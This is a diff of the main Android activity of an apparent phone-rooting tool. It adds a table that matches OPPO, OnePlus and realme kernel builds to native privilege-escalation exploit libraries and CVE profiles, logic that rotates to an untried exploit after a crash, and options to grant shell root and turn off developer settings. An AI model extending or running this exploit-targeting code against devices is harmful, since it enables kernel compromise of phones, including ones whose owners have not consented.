@@ -29,6 +29,7 @@ import android.graphics.drawable.GradientDrawable;
 import android.graphics.drawable.RippleDrawable;
 import android.database.Cursor;
 import android.net.Uri;
+import android.net.VpnService;
 import android.os.Build;
 import android.os.Bundle;
 import android.os.Environment;
@@ -43,6 +44,7 @@ import android.view.Window;
 import android.view.WindowManager;
 import android.widget.Button;
 import android.widget.CheckBox;
+import android.widget.CompoundButton;
 import android.widget.FrameLayout;
 import android.widget.LinearLayout;
 import android.widget.ProgressBar;
@@ -57,10 +59,13 @@ import java.io.FileOutputStream;
 import java.io.InputStream;
 import java.io.InputStreamReader;
 import java.io.OutputStream;
+import java.io.RandomAccessFile;
 import java.net.HttpURLConnection;
 import java.net.URL;
 import java.util.ArrayList;
 import java.util.List;
+import java.util.regex.Matcher;
+import java.util.regex.Pattern;
 
 import org.json.JSONArray;
 import org.json.JSONObject;
@@ -71,6 +76,7 @@ import org.json.JSONObject;
  */
 public class MainActivity extends Activity {
     private static final int REQ = 1001;
+    private static final int REQ_VPN = 1002;
     private static final String[] UPDATE_URLS = {
             /* Ordered by measured reachability, not by preference:
              * raw/ghfast/ghproxy routinely time out here, the two proxies below
@@ -109,6 +115,24 @@ public class MainActivity extends Activity {
     private static final int CARD = 0xEE0F2031;
     private static final int CARD_STROKE = 0xFF1E3A52;
     private static final String REPO_URL = "https://github.com/touchscale/Oplus-Multi-Root";
+    /* 运行日志文件（/data/local/tmp）；自动快照与导出共用这份清单。 */
+    /** 导出日志时批量读取的看门狗超时（毫秒）。 */
+    private static final long EXPORT_WAIT_MS = 25000;
+    private static final String[] RUN_LOG_FILES = {
+            "/data/local/tmp/timer98260.log",
+            "/data/local/tmp/cve99491_findn5/tool.log",
+            "/data/local/tmp/cve99491_findn5/late-load.txt",
+            "/data/local/tmp/cve99491/tool.log",
+            "/data/local/tmp/cve99491/exp.log",
+            "/data/local/tmp/cve99491/exp2.log",
+            "/data/local/tmp/shark_ic.log",
+            "/data/local/tmp/shark_last.log",
+            "/data/local/tmp/ghostlock49.log",
+            "/data/local/tmp/ghostlock49_ksu.log",
+            "/data/local/tmp/cve143204.log",
+            "/data/local/tmp/cve99491_run.log",
+            "/data/local/tmp/cve143204_61821.log",
+    };
     private static final String AUTHOR_URL = "https://www.coolapk.com/u/17782616";
     private static final String QQ_GROUP_URL = "https://qun.qq.com/universal-share/share?ac=1&authKey=5zqzvzMIhafGRZCdtEY0BrIq33Cf%2BlLeY%2F6BmEGjITuFpRCdB3niWi2jT9K32QbD&busi_data=eyJncm91cENvZGUiOiI3MTMxMDQwMjYiLCJ0b2tlbiI6InNtd0o0RVQ0MDZBSHhoSldWNjkrVWhYL3dpVkN5Y1dpaVNqOS9qc3k4bDgycllVeEtUZmJrN0M2VEJ4aDZSQ0kiLCJ1aW4iOiI4NjM1MTY5NTgifQ%3D%3D&data=qt1QIrcvr7dyw3wLJ5X0qxQuV_t0LQtFM1WIekHhmM6LIDxucYRoBVAZdKQ44Huj2Lp3Zorh_vYZ4sv62rAJGw&svctype=4&tempid=h5_group_info";
     private static final int TEXT = 0xFFEAF4FF;
@@ -119,6 +143,8 @@ public class MainActivity extends Activity {
 
     /* release, runner library, runner argument, payload command (optional) */
     private static final String[][] MAP = {
+            // OPPO A2x 5G PJS110 Android 14 (4.19.191+) GhostLock 4.19
+            {"4.19.191+", "libghostlock49.so", "--load-prebuilt-profile", ""},
             // OPPO Reno PCAM00 Android 11 (4.9.227-perf+) experimental GhostLock
             {"4.9.227-perf+", "libghostlock49.so", "--load-prebuilt-profile", ""},
             // 6.1.157 - OnePlus 12 / Ace5 / 13R family
@@ -126,8 +152,24 @@ public class MainActivity extends Activity {
             {"6.1.157-android14-11-o-ge6e1b4945763", "libk61157.so", "ksu", "yes"},
             {"6.1.157-android14-11-o-g7cdd565ce1ed", "libkace5.so", "ksu", "yes"},
             {"6.1.157-android14-11-o-gaf313efe1149", "libkace5.so", "ksu", "yes"},
+            // OnePlus Turbo 6V 17.0.0.101 (6.1.157 g5f64f501685f, identical layout to OnePlus 12)
+            {"6.1.157-android14-11-o-g5f64f501685f", "libk61157.so", "ksu", "yes"},
+            // OnePlus 12 CPH2581 17.0.2.300 (6.1.157 g9cea0a157758)
+            {"6.1.157-android14-11-o-g9cea0a157758", "libk61157.so", "ksu", "yes"},
+            // OnePlus 12 EU/Global 17.0.2.300 (6.1.157 g8d67660c4543)
+            {"6.1.157-android14-11-o-g8d67660c4543", "libk61157.so", "ksu", "yes"},
+            // OPPO Find X7 Ultra / 卫星通信版 17.0.2.300 (6.1.157 g7aec5f0fcc25)
+            {"6.1.157-android14-11-o-g7aec5f0fcc25", "libk61157.so", "ksu", "yes"},
             // OnePlus Ace 3 Pro / Ace 3V ColorOS 17.0.1.200 (98260 Timer only)
             {"6.1.157-android14-11-o-gfa18a61ca1b1", "libtimer98260.so", "timer", ""},
+            // OPPO Pad 3 (OPD2405) 16.0.5.1301
+            {"6.1.157-android14-11-o-g80a775ace889", "libtimer98260.so", "timer", ""},
+            // OPPO Reno13 / Reno13 Pro ColorOS 17.0.1.210 (6.1.172 gf87ad508a2ff)
+            {"6.1.172-android14-11-o-gf87ad508a2ff", "libtimer98260.so", "timer", ""},
+            // OPPO Find X7 17.0.2.301 (6.1.172 gda8dce8b8555)
+            {"6.1.172-android14-11-o-gda8dce8b8555", "libtimer98260.so", "timer", ""},
+            // realme Neo7 17.0.0.105 (6.1.157 g7335883bfebb)
+            {"6.1.157-android14-11-o-g7335883bfebb", "libtimer98260.so", "timer", ""},
             // OnePlus Ace 5 (PKG110) ColorOS 17.0.1.200
             {"6.1.157-android14-11-o-gdc612721d560", "libtimer98260.so", "timer", ""},
             // OnePlus Ace 5 竞速版 16.0.5.701
@@ -142,6 +184,8 @@ public class MainActivity extends Activity {
             {"6.1.157-android14-11-o-gb97151f644be", "libtimer98260.so", "timer", ""},
             // OPPO Find X8s+ PLB110 15.0.1.605 / OnePlus 13 15.0.0.851 (6.6.66 g4dc61d72e02f)
             {"6.6.66-android15-8-g4dc61d72e02f-abogki415959920-4k", "libtimer98260.so", "timer", ""},
+            // realme 10 Pro+ (RMX3687) 15.0.0.1630 (6.6.82 g3b30dff93dd7)
+            {"6.6.82-android15-8-o-g3b30dff93dd7-4k", "libtimer98260.so", "timer", ""},
             // 6.6.118 - OnePlus 13 / Ace6 / Find X8 Ultra / Realme GT8 / K13 ...
             {"6.6.118-android15-8-gc4127a25dcf3-ab15863337-4k", "libk66118.so", "run", ""},
             {"6.6.118-android15-8-gb1422e39c313-abogki552867473-4k", "libk66118.so", "run", ""},
@@ -152,6 +196,8 @@ public class MainActivity extends Activity {
             {"6.6.118-android15-8-g93e223c276e7-abogki500782043-4k", "libk66118.so", "run", ""},
             // realme GT7 Pro 15.0.0.510 (6.6.30 g013ec21bba94)
             {"6.6.30-android15-8-g013ec21bba94-abogki383916444-4k", "libk66118.so", "run", ""},
+            // OPPO Find X8 (PKB110) 15.0.0.204 (6.6.30 gc6f5283046c6)
+            {"6.6.30-android15-8-gc6f5283046c6-ab12364222-4k", "libk66118.so", "run", ""},
             {"6.6.118-android15-8-gec30016c2cfd-abogki573470180-4k", "libk66118.so", "run", ""},
             // 6.12.38 - Ace6T / Realme Neo8
             {"6.12.38-android16-5-g844001fb8721-ab14552068-4k", "libk61238.so", "run", ""},
@@ -177,6 +223,8 @@ public class MainActivity extends Activity {
             {"5.15.197-android13-8-o-01215-gebb3f44fc108", "libtimer98260.so", "timer", ""},
             // realme GT5 150W 16.0.5.1300
             {"5.15.197-android13-8-o-01214-gbee5b6ef6244", "libtimer98260.so", "timer", ""},
+            // OPPO K13s 5G (PLL110) 16.0.5.1301 (5.15.197 g85a48af44353)
+            {"5.15.197-android13-8-o-01328-g85a48af44353", "libtimer98260.so", "timer", ""},
             {"6.12.69-android16-6-gb1d12d482d76-ab16966461-4k", "libcph2841.so", "run", ""},
             // realme GT8 Pro 16.0.10.501 (6.12.23 gb2a876903b49)
             {"6.12.23-android16-5-gb2a876903b49-ab14541642-4k", "libk61238.so", "run", ""},
@@ -190,6 +238,8 @@ public class MainActivity extends Activity {
             {"6.18.21-android17-5-o-g22682f37bda8-4k", "libk99491real.so", "--mode=real_cred", ""},
             // realme V70 17.0.1.100
             {"6.18.21-android17-5-o-gc3fe2bc1b709-4k", "libtimer98260.so", "timer", ""},
+            // OPPO A96 5G (PFUM10) 5.4.254 g977b99b1fbb9 - CVE-2026-143204 experimental
+            {"5.4.254-qgki-g977b99b1fbb9", "uar_pfum10", "profile_pfum10_54254_cve143204.json", ""},
     };
 
     private final Handler ui = new Handler(Looper.getMainLooper());
@@ -213,6 +263,8 @@ public class MainActivity extends Activity {
     private TextView exploitHint;
     private TextView deviceText;
     private CheckBox sameBoot;
+    private CheckBox allowShell;
+    private CheckBox autoDisableDevopts;
     private TextView updateBtn;
     private TextView managerSelector;
     private boolean updating;
@@ -232,9 +284,69 @@ public class MainActivity extends Activity {
                     append("授权结果: " + requestCode + " -> " + grantResult);
                     if (grantResult == PackageManager.PERMISSION_GRANTED) {
                         Shz.setPermissionGranted(true);
-                        append("[+] Shizuku 授权已通过，正在刷新状态。");
+                        append("[+] " + Shz.channelName() + " 授权已通过，正在刷新状态。");
                     }
                     refreshShizuku(false);
+                }
+            };
+
+    /* Shizuku 服务启动 / 挂掉时自动刷新状态，不用手动点「检查状态」。 */
+    private final rikka.shizuku.Shizuku.OnBinderReceivedListener binderReceivedListener =
+            new rikka.shizuku.Shizuku.OnBinderReceivedListener() {
+                @Override public void onBinderReceived() {
+                    ui.postDelayed(new Runnable() {
+                        @Override public void run() {
+                            /* MonetSU 也会往 .shizuku 端点投 binder；等它自己的
+                             * .monetsu 端点到了再判通道，避免重复日志。 */
+                            if (!Shz.monetPing())
+                                append("[+] Shizuku 服务已连接，自动刷新状态。");
+                            refreshShizuku(false);
+                        }
+                    }, 1200);
+                }
+            };
+
+    private final com.monetcarlos.monetsu.MonetSU.OnRequestPermissionResultListener monetPermListener =
+            new com.monetcarlos.monetsu.MonetSU.OnRequestPermissionResultListener() {
+                @Override public void onRequestPermissionResult(int requestCode, int grantResult) {
+                    append("授权结果(MonetSU): " + requestCode + " -> " + grantResult);
+                    if (grantResult == PackageManager.PERMISSION_GRANTED) {
+                        Shz.setPermissionGranted(true);
+                        append("[+] MonetSU 授权已通过，正在刷新状态。");
+                    }
+                    refreshShizuku(false);
+                }
+            };
+
+    private final com.monetcarlos.monetsu.MonetSU.OnBinderReceivedListener monetBinderListener =
+            new com.monetcarlos.monetsu.MonetSU.OnBinderReceivedListener() {
+                @Override public void onBinderReceived() {
+                    ui.post(new Runnable() {
+                        @Override public void run() {
+                            append("[+] MonetSU 服务已连接，自动刷新状态。");
+                            refreshShizuku(false);
+                        }
+                    });
+                }
+            };
+
+    private final com.monetcarlos.monetsu.MonetSU.OnBinderDeadListener monetDeadListener =
+            new com.monetcarlos.monetsu.MonetSU.OnBinderDeadListener() {
+                @Override public void onBinderDead() {
+                    ui.post(new Runnable() {
+                        @Override public void run() { refreshShizuku(false); }
+                    });
+                }
+            };
+
+    private final rikka.shizuku.Shizuku.OnBinderDeadListener binderDeadListener =
+            new rikka.shizuku.Shizuku.OnBinderDeadListener() {
+                @Override public void onBinderDead() {
+                    ui.post(new Runnable() {
+                        @Override public void run() {
+                            refreshShizuku(false);
+                        }
+                    });
                 }
             };
 
@@ -273,19 +385,61 @@ public class MainActivity extends Activity {
         if (!nowBoot.isEmpty() && !nowBoot.equals(lastBoot)
                 && ("fail".equals(lastResult) || "started".equals(lastResult))
                 && options.size() > 1 && !keepCphOnPmb110) {
+            /* 轮转：记住这次“全试一遍”周期里试过的选项，优先选没试过的；
+             * 只有全试过了才归零重来。旧的“第一个 != 上次”会在两条链之间
+             * 来回（99491 <-> 143204），剩下的那条永远轮不到。 */
+            java.util.List<String> tried = new java.util.ArrayList<String>();
+            String triedRaw = prefs.getString("tried_ids", "");
+
+            for (String t : triedRaw.split(","))
+                if (t.length() > 0) tried.add(t);
+            if (lastId != null && lastId.length() > 0 && !tried.contains(lastId))
+                tried.add(lastId);
+            int pick = -1;
+
             for (int i = 0; i < options.size(); i++) {
-                if (options.get(i).available && !options.get(i).id.equals(lastId)) {
-                    selectedOption = i;
-                    switched = true;
+                if (options.get(i).available && !tried.contains(options.get(i).id)) {
+                    pick = i;
                     break;
                 }
             }
+            if (pick < 0) {
+                tried.clear();          /* 全试过一遍 → 从头再来 */
+                tried.add(lastId);
+                for (int i = 0; i < options.size(); i++) {
+                    if (options.get(i).available && !options.get(i).id.equals(lastId)) {
+                        pick = i;
+                        break;
+                    }
+                }
+            }
+            if (pick >= 0) {
+                selectedOption = pick;
+                tried.add(options.get(pick).id);
+                switched = true;
+            }
+            StringBuilder tb = new StringBuilder();
+
+            for (int i = 0; i < tried.size(); i++) {
+                if (i > 0) tb.append(',');
+                tb.append(tried.get(i));
+            }
+            prefs.edit().putString("tried_ids", tb.toString()).apply();
         }
         homePage = buildUi();
         setContentView(buildRoot());
 
         try {
             rikka.shizuku.Shizuku.addRequestPermissionResultListener(permListener);
+        } catch (Throwable ignored) {}
+        try {
+            rikka.shizuku.Shizuku.addBinderReceivedListenerSticky(binderReceivedListener);
+            rikka.shizuku.Shizuku.addBinderDeadListener(binderDeadListener);
+        } catch (Throwable ignored) {}
+        try {
+            com.monetcarlos.monetsu.MonetSU.addRequestPermissionResultListener(monetPermListener);
+            com.monetcarlos.monetsu.MonetSU.addBinderReceivedListenerSticky(monetBinderListener);
+            com.monetcarlos.monetsu.MonetSU.addBinderDeadListener(monetDeadListener);
         } catch (Throwable ignored) {}
 
         restoreLog();
@@ -297,7 +451,7 @@ public class MainActivity extends Activity {
         append("[os] Android " + Build.VERSION.RELEASE + " (sdk " + Build.VERSION.SDK_INT
                 + ") / " + sysProp("ro.build.version.oplusrom", "unknown")
                 + " / " + Build.DISPLAY + " / " + deviceName());
-        append("等待操作。请先检查 Shizuku 并授权。");
+        append("等待操作。");
         if (switched) {
             append("上次漏洞 " + lastId + " 未成功或导致重启；检测到新开机，已默认切换到 "
                     + options.get(selectedOption).title + "。");
@@ -306,6 +460,7 @@ public class MainActivity extends Activity {
             append("[!] 本次开机已经尝试过提权。请先重启手机；同一开机重复执行会显著增加黄屏/panic 风险。");
         }
         refreshShizuku(false);
+        autoReconnectWadb(true);
         checkForUpdates(true);
     }
 
@@ -314,12 +469,22 @@ public class MainActivity extends Activity {
         super.onResume();
         cleanupOldUpdateApks(this, false);
         if (shizukuChip != null && !running) refreshShizuku(false);
+        if (!running) autoReconnectWadb(false);
     }
 
     @Override
     protected void onDestroy() {
         try {
             rikka.shizuku.Shizuku.removeRequestPermissionResultListener(permListener);
+        } catch (Throwable ignored) {}
+        try {
+            rikka.shizuku.Shizuku.removeBinderReceivedListener(binderReceivedListener);
+            rikka.shizuku.Shizuku.removeBinderDeadListener(binderDeadListener);
+        } catch (Throwable ignored) {}
+        try {
+            com.monetcarlos.monetsu.MonetSU.removeRequestPermissionResultListener(monetPermListener);
+            com.monetcarlos.monetsu.MonetSU.removeBinderReceivedListener(monetBinderListener);
+            com.monetcarlos.monetsu.MonetSU.removeBinderDeadListener(monetDeadListener);
         } catch (Throwable ignored) {}
         try { unregisterReceiver(wadbStateReceiver); } catch (Throwable ignored) {}
         super.onDestroy();
@@ -629,7 +794,7 @@ public class MainActivity extends Activity {
         rblp.topMargin = dp(12);
         actionCard.addView(runBtn, rblp);
 
-        TextView hint = label("需要 Root 管理器与 Shizuku / 无线 ADB 授权；建议冷启动后只执行一次。", 10.5f, 0xFF6F8AA3);
+        TextView hint = label("需要 Root 管理器；143204 直接应用内执行，其余漏洞需要 Shizuku / 无线 ADB 授权；建议冷启动后只执行一次。", 10.5f, 0xFF6F8AA3);
         LinearLayout.LayoutParams hlp = new LinearLayout.LayoutParams(
                 LinearLayout.LayoutParams.MATCH_PARENT, LinearLayout.LayoutParams.WRAP_CONTENT);
         hlp.topMargin = dp(10);
@@ -646,6 +811,42 @@ public class MainActivity extends Activity {
                 LinearLayout.LayoutParams.MATCH_PARENT, LinearLayout.LayoutParams.WRAP_CONTENT);
         sblp.topMargin = dp(8);
         actionCard.addView(sameBoot, sblp);
+
+        allowShell = new CheckBox(this);
+        allowShell.setText("提权后放行 shell 获取 root（allow_shell）");
+        allowShell.setTextSize(10.5f);
+        allowShell.setTextColor(MUTED);
+        allowShell.setChecked(prefs.getBoolean("allow_shell", true));
+        allowShell.setButtonTintList(new ColorStateList(
+                new int[][]{new int[]{android.R.attr.state_checked}, new int[]{}},
+                new int[]{ACCENT, 0xFF5F7C95}));
+        allowShell.setOnCheckedChangeListener(new CompoundButton.OnCheckedChangeListener() {
+            @Override public void onCheckedChanged(CompoundButton buttonView, boolean isChecked) {
+                prefs.edit().putBoolean("allow_shell", isChecked).apply();
+            }
+        });
+        LinearLayout.LayoutParams aslp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT, LinearLayout.LayoutParams.WRAP_CONTENT);
+        aslp.topMargin = dp(2);
+        actionCard.addView(allowShell, aslp);
+
+        autoDisableDevopts = new CheckBox(this);
+        autoDisableDevopts.setText("提权成功后自动关闭开发者选项");
+        autoDisableDevopts.setTextSize(10.5f);
+        autoDisableDevopts.setTextColor(MUTED);
+        autoDisableDevopts.setChecked(prefs.getBoolean("auto_disable_devopts", false));
+        autoDisableDevopts.setButtonTintList(new ColorStateList(
+                new int[][]{new int[]{android.R.attr.state_checked}, new int[]{}},
+                new int[]{ACCENT, 0xFF5F7C95}));
+        autoDisableDevopts.setOnCheckedChangeListener(new CompoundButton.OnCheckedChangeListener() {
+            @Override public void onCheckedChanged(CompoundButton buttonView, boolean isChecked) {
+                prefs.edit().putBoolean("auto_disable_devopts", isChecked).apply();
+            }
+        });
+        LinearLayout.LayoutParams adlp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT, LinearLayout.LayoutParams.WRAP_CONTENT);
+        adlp.topMargin = dp(2);
+        actionCard.addView(autoDisableDevopts, adlp);
 
         /* ---------- log ---------- */
         LinearLayout logCard = card();
@@ -1263,6 +1464,7 @@ public class MainActivity extends Activity {
         t.setGravity(Gravity.CENTER);
         t.setPadding(dp(10), dp(5), dp(10), dp(5));
         t.setSingleLine(true);
+        t.setEllipsize(android.text.TextUtils.TruncateAt.END);
         return t;
     }
 
@@ -1355,6 +1557,12 @@ public class MainActivity extends Activity {
         }
         if (rel.startsWith("6.6.118-android15-8-") && rel.contains("gec30016c2cfd")) {
             return rowFor("6.6.118-android15-8-gec30016c2cfd-abogki573470180-4k");
+        }
+        if (rel.startsWith("5.15.197-android13-8-") && rel.contains("g85a48af44353")) {
+            return rowFor("5.15.197-android13-8-o-01328-g85a48af44353");
+        }
+        if (rel.startsWith("6.1.157-android14-11-") && rel.contains("g8d67660c4543")) {
+            return rowFor("6.1.157-android14-11-o-g8d67660c4543");
         }
         return null;
     }
@@ -1471,7 +1679,7 @@ public class MainActivity extends Activity {
         new Thread(new Runnable() {
             @Override public void run() {
                 final String st = Shz.status();
-                if (verbose) append("\n--- Shizuku ---\n" + st);
+                if (verbose) append("\n--- Shizuku / MonetSU ---\n" + st);
                 final boolean ping = Shz.pingOK();
                 final boolean granted = Shz.permGranted();
                 final boolean wadb = WirelessAdb.isConnected();
@@ -1487,15 +1695,15 @@ public class MainActivity extends Activity {
                                     setChip(statusChip, "就绪", CHIP_BLUE);
                             }
                         } else if (!ping) {
-                            setChip(shizukuChip, "Shizuku 未运行（可用无线调试）", CHIP_RED);
+                            setChip(shizukuChip, Shz.channelName() + " 未运行", CHIP_RED);
                             setChip(managerChip, "管理器待检查", CHIP_GRAY);
                             if (statusChip.getText().toString().equals("待检查"))
                                 setChip(statusChip, "未就绪", CHIP_RED);
                         } else if (!granted) {
-                            setChip(shizukuChip, "Shizuku 待授权", CHIP_AMBER);
+                            setChip(shizukuChip, Shz.channelName() + " 待授权", CHIP_AMBER);
                             setChip(managerChip, "管理器待检查", CHIP_GRAY);
                         } else {
-                            setChip(shizukuChip, "Shizuku 已授权", CHIP_GREEN);
+                            setChip(shizukuChip, Shz.channelName() + " 已授权", CHIP_GREEN);
                             if (!running) {
                                 String st = statusChip.getText().toString();
                                 if (st.equals("待检查") || st.equals("未就绪") || st.equals("就绪"))
@@ -1505,6 +1713,7 @@ public class MainActivity extends Activity {
                     }
                 });
                 if (wadb || (ping && granted)) checkManager(verbose);
+                if (wadb || (ping && granted)) snapshotRunLogs();
             }
         }).start();
     }
@@ -1516,16 +1725,35 @@ public class MainActivity extends Activity {
             if (i > 0) alts.append('|');
             alts.append(MANAGERS[i][1]);
         }
+        /* 无线 ADB 的 legacy "shell:" 服务带 pty，输出行尾是 \r\n；原来
+         * 用 grep -E '^package:(...)$' 的 $ 锚点在有 \r 时匹配不到任何行，
+         * 于是管理器被误判成"未安装"。改成直接列全部包、在 Java 侧剥掉 \r
+         * 后按行精确比较。 */
         String out = Shz.exec(new String[]{"/system/bin/sh", "-c",
-                "pm list packages | grep -E '^package:(" + alts + ")$'"}, env, "/");
-        if (verbose) append("[manager] " + out.trim());
-        boolean selected = false;
-        for (int i = 0; i < MANAGERS.length; i++) {
-            if (out.contains("package:" + managerPkg)) { selected = true; break; }
+                "pm list packages"}, env, "/");
+        java.util.Set<String> installed = new java.util.HashSet<String>();
+        try {
+            for (String line : out.replace("\r", "").split("\n")) {
+                line = line.trim();
+                if (line.startsWith("package:"))
+                    installed.add(line.substring("package:".length()));
+            }
+        } catch (Throwable ignored) {}
+        if (verbose) {
+            /* 别再整份打印 pm list packages（几百个包）：只列出命中的管理器。 */
+            StringBuilder hit = new StringBuilder();
+            for (int i = 0; i < MANAGERS.length; i++) {
+                if (installed.contains(MANAGERS[i][1])) {
+                    if (hit.length() > 0) hit.append(", ");
+                    hit.append(MANAGERS[i][2]);
+                }
+            }
+            append("[manager] 已安装管理器: " + (hit.length() > 0 ? hit : "（无）"));
         }
+        boolean selected = installed.contains(managerPkg);
         if (!managerManual && !selected) {
             for (int i = 0; i < MANAGERS.length; i++) {
-                if (out.contains("package:" + MANAGERS[i][1])) {
+                if (installed.contains(MANAGERS[i][1])) {
                     applyManager(i);
                     selected = true;
                     break;
@@ -1720,39 +1948,132 @@ public class MainActivity extends Activity {
         }
     }
 
+    /** 数字输入框，和卡片里的深色底一个风格。 */
+    private android.widget.EditText wadbField(String hint, String value) {
+        android.widget.EditText e = new android.widget.EditText(this);
+        e.setHint(hint);
+        e.setHintTextColor(0xFF5D7C95);
+        e.setTextColor(TEXT);
+        e.setTextSize(15f);
+        e.setSingleLine(true);
+        e.setIncludeFontPadding(false);
+        e.setInputType(android.text.InputType.TYPE_CLASS_NUMBER);
+        e.setBackground(roundedStroke(0xFF08131F, 14, 0xFF172C3F));
+        e.setPadding(dp(14), dp(11), dp(14), dp(11));
+        if (value != null && value.length() > 0) e.setText(value);
+        return e;
+    }
+
     private void showWirelessDialog() {
         final LinearLayout box = new LinearLayout(this);
         box.setOrientation(LinearLayout.VERTICAL);
-        int pad = dp(20);
-        box.setPadding(pad, dp(8), pad, 0);
-        final android.widget.EditText pairPort = new android.widget.EditText(this);
-        pairPort.setHint("配对端口（配对码弹窗里的端口）");
-        pairPort.setInputType(android.text.InputType.TYPE_CLASS_NUMBER);
-        pairPort.setText(prefs.getString("wadb_pair_port", ""));
-        final android.widget.EditText code = new android.widget.EditText(this);
-        code.setHint("配对码（6 位数字）");
-        code.setInputType(android.text.InputType.TYPE_CLASS_NUMBER);
-        final android.widget.EditText connPort = new android.widget.EditText(this);
-        connPort.setHint("连接端口（无线调试主界面的端口）");
-        connPort.setInputType(android.text.InputType.TYPE_CLASS_NUMBER);
-        connPort.setText(prefs.getString("wadb_conn_port", ""));
-        box.addView(pairPort);
-        box.addView(code);
-        box.addView(connPort);
+        box.setPadding(dp(22), dp(20), dp(22), dp(16));
+        box.setBackground(roundedStroke(CARD, 22, CARD_STROKE));
 
-        final AlertDialog dlg = new AlertDialog.Builder(this)
-                .setTitle("无线调试（ADB）")
-                .setMessage("先在系统的开发者选项里打开“无线调试”。\n"
-                        + "1. 点“使用配对码配对设备”，把弹窗里的端口和配对码填到前两栏。\n"
-                        + "2. 无线调试主界面“IP 地址和端口”的端口填到第三栏。\n"
-                        + "3. 点“配对并连接”。")
-                .setView(box)
-                .setPositiveButton("配对并连接", null)
-                .setNeutralButton("仅连接", null)
-                .setNegativeButton("取消", null)
-                .create();
-        dlg.show();
-        dlg.getButton(AlertDialog.BUTTON_POSITIVE).setOnClickListener(new View.OnClickListener() {
+        TextView title = label("无线调试（ADB）", 19f, TEXT);
+        title.setTypeface(null, android.graphics.Typeface.BOLD);
+        box.addView(title);
+
+        TextView tip = new TextView(this);
+        tip.setText("先在系统开发者选项里打开“无线调试”。\n"
+                + "① 点“使用配对码配对设备”，把弹窗里的端口和 6 位配对码填到前两栏；\n"
+                + "② 无线调试主界面“IP 地址和端口”的端口填到第三栏；\n"
+                + "③ 点“配对并连接”。\n"
+                + "配对过一次后，重启 App 会自动重连，不用再填。");
+        tip.setTextSize(11.5f);
+        tip.setTextColor(MUTED);
+        tip.setLineSpacing(dp(4), 1.05f);
+        LinearLayout.LayoutParams tlp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT, LinearLayout.LayoutParams.WRAP_CONTENT);
+        tlp.topMargin = dp(8);
+        box.addView(tip, tlp);
+
+        TextView l1 = label("配对端口", 11f, 0xFF9BC7DE);
+        LinearLayout.LayoutParams l1p = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.WRAP_CONTENT, LinearLayout.LayoutParams.WRAP_CONTENT);
+        l1p.topMargin = dp(14);
+        box.addView(l1, l1p);
+        final android.widget.EditText pairPort = wadbField("配对码弹窗里的端口",
+                prefs.getString("wadb_pair_port", ""));
+        LinearLayout.LayoutParams f1p = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT, LinearLayout.LayoutParams.WRAP_CONTENT);
+        f1p.topMargin = dp(5);
+        box.addView(pairPort, f1p);
+
+        TextView l2 = label("配对码", 11f, 0xFF9BC7DE);
+        LinearLayout.LayoutParams l2p = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.WRAP_CONTENT, LinearLayout.LayoutParams.WRAP_CONTENT);
+        l2p.topMargin = dp(10);
+        box.addView(l2, l2p);
+        final android.widget.EditText code = wadbField("6 位数字", "");
+        LinearLayout.LayoutParams f2p = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT, LinearLayout.LayoutParams.WRAP_CONTENT);
+        f2p.topMargin = dp(5);
+        box.addView(code, f2p);
+
+        TextView l3 = label("连接端口", 11f, 0xFF9BC7DE);
+        LinearLayout.LayoutParams l3p = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.WRAP_CONTENT, LinearLayout.LayoutParams.WRAP_CONTENT);
+        l3p.topMargin = dp(10);
+        box.addView(l3, l3p);
+        final android.widget.EditText connPort = wadbField("无线调试主界面的端口",
+                prefs.getString("wadb_conn_port", ""));
+        LinearLayout.LayoutParams f3p = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT, LinearLayout.LayoutParams.WRAP_CONTENT);
+        f3p.topMargin = dp(5);
+        box.addView(connPort, f3p);
+
+        View div = new View(this);
+        div.setBackgroundColor(0xFF1E3A52);
+        LinearLayout.LayoutParams dlp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT, dp(1));
+        dlp.topMargin = dp(16);
+        dlp.bottomMargin = dp(14);
+        box.addView(div, dlp);
+
+        LinearLayout row = new LinearLayout(this);
+        row.setOrientation(LinearLayout.HORIZONTAL);
+        TextView cancel = dialogButton("取消", MUTED, 0xFF163047, false);
+        LinearLayout.LayoutParams clp = new LinearLayout.LayoutParams(0,
+                LinearLayout.LayoutParams.WRAP_CONTENT, 0.8f);
+        clp.rightMargin = dp(10);
+        row.addView(cancel, clp);
+        TextView onlyConn = dialogButton("仅连接", 0xFF9BC7DE, 0xFF163047, false);
+        LinearLayout.LayoutParams olp = new LinearLayout.LayoutParams(0,
+                LinearLayout.LayoutParams.WRAP_CONTENT, 1f);
+        olp.rightMargin = dp(10);
+        row.addView(onlyConn, olp);
+        TextView pairGo = dialogButton("配对并连接", 0xFF04201C, ACCENT, true);
+        row.addView(pairGo, new LinearLayout.LayoutParams(0,
+                LinearLayout.LayoutParams.WRAP_CONTENT, 1.4f));
+        box.addView(row);
+
+        final AlertDialog dlg = new AlertDialog.Builder(this).setView(box).create();
+        cancel.setOnClickListener(new View.OnClickListener() {
+            @Override public void onClick(View v) { dlg.dismiss(); }
+        });
+        onlyConn.setOnClickListener(new View.OnClickListener() {
+            @Override public void onClick(View v) {
+                final String cp = connPort.getText().toString().trim();
+                if (cp.isEmpty()) {
+                    Toast.makeText(MainActivity.this, "请填写连接端口",
+                            Toast.LENGTH_SHORT).show();
+                    return;
+                }
+                prefs.edit().putString("wadb_conn_port", cp).apply();
+                dlg.dismiss();
+                new Thread(new Runnable() {
+                    @Override public void run() {
+                        try {
+                            connectWireless(Integer.parseInt(cp));
+                        } catch (Throwable t) {
+                            append("[-] 无线连接异常: " + t);
+                        }
+                    }
+                }).start();
+            }
+        });
+        pairGo.setOnClickListener(new View.OnClickListener() {
             @Override public void onClick(View v) {
                 final String pp = pairPort.getText().toString().trim();
                 final String cd = code.getText().toString().trim();
@@ -1783,26 +2104,19 @@ public class MainActivity extends Activity {
                 }).start();
             }
         });
-        dlg.getButton(AlertDialog.BUTTON_NEUTRAL).setOnClickListener(new View.OnClickListener() {
-            @Override public void onClick(View v) {
